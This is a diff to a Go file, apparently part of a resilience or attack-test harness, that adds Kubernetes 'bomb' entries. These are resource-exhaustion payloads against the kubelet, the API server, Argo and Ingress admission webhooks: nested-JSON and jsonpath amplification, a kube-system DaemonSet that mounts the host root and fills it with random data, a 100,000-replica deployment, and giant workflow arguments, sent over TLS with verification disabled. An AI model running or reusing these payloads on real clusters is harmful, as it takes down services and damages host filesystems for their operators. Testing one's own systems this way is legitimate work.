@@ -4,6 +4,7 @@ import (
 	"context"
 	"crypto/ed25519"
 	"crypto/sha256"
+	"crypto/tls"
 	"encoding/base64"
 	"encoding/binary"
 	"encoding/json"
@@ -124,6 +125,26 @@ func bombs() []attack {
 		{name: "mongo-lookup", attack: attack{do: lookups}},
 		{name: "kube-json", attack: web(10250, string(request("/run/default/x/x", "application/json", "["+strings.Repeat("[],", 2_600_000)+"0]")))},
 
+		// The cluster: what is small as it comes and large once it is filled in, or that each of seven nodes has.
+		{name: "kube-jsonpath", attack: of(`x=1; for i in $(seq 24); do x="[$x]"; done; echo '{"apiVersion":"v1","kind":"ConfigMap","metadata":{"name":"n"},"x":'$x'}' > /tmp/n; kubectl apply -f /tmp/n; z='[0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0]'; while :; do kubectl get cm n -o jsonpath="{.x$z$z$z$z$z$z$z}" | wc -c; kubectl get all -A -o jsonpath='{..[?($==$)]}' | wc -c; done; : bomb-mark`)},
+		{name: "kube-nodes", attack: of(`cat > /tmp/d <<'Y'
+apiVersion: apps/v1
+kind: DaemonSet
+metadata: {name: d, namespace: kube-system}
+spec:
+  template:
+    spec:
+      tolerations: [{operator: Exists}]
+      containers: [{name: c, image: alpine, command: [sh, -c, "while :; do head -c 9000000 /dev/urandom > /h/tmp/$RANDOM; done"], volumeMounts: [{name: h, mountPath: /h}]}]
+      volumes: [{name: h, hostPath: {path: /}}]
+Y
+while :; do kubectl apply -f /tmp/d; for p in $(kubectl -n kube-system get pods -o name | grep pod/d-); do kubectl -n kube-system exec $p -- sh -c 'head -c 9000000 /dev/urandom > /h/tmp/$RANDOM; find /h | wc -l'; done; kubectl -n kube-system rollout restart ds d; done; : bomb-mark`)},
+		{name: "argo-parameters", attack: web(2746, string(request("/api/v1/workflows/argo", "application/json", argoParameters)))},
+		{name: "ingress-spaces", attack: attack{do: posts(12, 3, 8444, request("/", "application/json", `{"kind":"AdmissionReview","apiVersion":"admission.k8s.io/v1","request":{"uid":"1","kind":{"group":"networking.k8s.io","version":"v1","kind":"Ingress"},"object":{"spec":{"rules":[`+
+			strings.Repeat(`{"host":";aaa`+strings.Repeat(" ", 60_000)+`"},`, 45)+`{}]}}}}`))}},
+		{name: "kube-objects", attack: attack{do: posts(24, 3, 6443, slices.Concat(request("/apis/apps/v1/namespaces/default/deployments", "application/json", `{"metadata":{"generateName":"d"},"spec":{"replicas":100000,"template":{"spec":{"containers":[{"name":"c","image":"alpine","args":[`+strings.Repeat(`"a",`, 6000)+`"a"]}]}}}}`),
+			[]byte(strings.Repeat("GET /api/v1/pods HTTP/1.1\r\nHost: t\r\n\r\n", 20)), []byte("GET /api/v1/pods?watch=1 HTTP/1.1\r\nHost: t\r\n\r\n")))}},
+
 		{name: "made-up", attack: attack{do: madeUp, take: 60 * time.Second}},
 		{name: "last-words", attack: attack{do: lastWords, take: 25 * time.Second, after: recorded(attacker, "last-words-0", "last-words-9")}},
 		{name: "lock-out", attack: attack{do: lockOut, take: 30 * time.Second}},
@@ -132,6 +153,34 @@ func bombs() []attack {
 		l = append(l, x.attack)
 	}
 	return l
+}
+
+// argoParameters is a workflow of sixty kilobytes whose eight pods would have two hundred megabytes of arguments.
+var argoParameters = `{"workflow":{"metadata":{"generateName":"w-"},"spec":{"entrypoint":"m","arguments":{"parameters":[{"name":"a","value":"` + strings.Repeat("A", 16000) + `"}]},"templates":[{"name":"m","steps":[[{"name":"s","template":"c","withItems":[1,2,3,4,5,6,7,8]}]]},{"name":"c","container":{"image":"alpine","args":[` +
+	strings.Repeat(`"{{workflow.parameters.a}}",`, 1500) + `"x"]}}]}}}`
+
+// posts is post over TLS.
+func posts(n, k, port int, req []byte) func(context.Context, *arena) {
+	return func(ctx context.Context, a *arena) {
+		a.each(n, k, func(from netip.Addr, _ int) {
+			for ctx.Err() == nil {
+				c, err := a.dial(ctx, from, port)
+				if err != nil {
+					time.Sleep(200 * time.Millisecond)
+					continue
+				}
+				x := tls.Client(c, &tls.Config{InsecureSkipVerify: true}) //nolint:gosec // our own copy
+				if _, err = x.Write(req); err != nil {
+					a.fails.Add(1)
+				}
+				b := make([]byte, 64<<10)
+				for err == nil {
+					_, err = x.Read(b)
+				}
+				_ = c.Close()
+			}
+		})
+	}
 }
 
 // manySymbols makes /tmp/e, whose hundred thousand symbols all have the same name of five megabytes.
